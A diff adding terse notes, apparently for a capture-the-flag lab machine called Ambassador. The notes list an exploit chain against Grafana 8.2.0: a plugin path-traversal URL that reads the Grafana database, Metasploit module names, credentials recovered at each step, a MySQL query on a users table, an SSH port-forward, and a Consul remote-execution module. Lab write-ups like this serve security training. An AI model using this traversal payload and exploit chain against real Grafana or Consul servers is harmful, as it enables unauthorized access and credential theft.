@@ -1,0 +1,25 @@
+SQL: http://ambassador.htb:3000/ | Grafana v.8.2.0
+--> searchsploit | LFI
+
+msf: auxiliary/scanner/http/grafana_plugin_traversal
+
+user: admin
+pass: messageInABottle685427
+
+db: http://ambassador.htb:3000/public/plugins/alertlist/../../../../../../../../var/lib/grafrana/grafrana.db
+table: data_source
+
+user: grafrana
+pass: grafrana
+
+$ mysql -u grafrana -p 'grafrana' -h 10.10.11.183 -P 3306 -D local
+grafrana> use whackywidget
+grafrana> SELECT * FROM users
+
+user: developer
+pass: anEnglishManInNewYork027468
+
+ssh developer@10.10.11.183 -L 8500:localhost:8500
+
+msf: exploit/multi/misc/consul_service_exec
+ACL-token: devloper:/opt/my-app$ git show
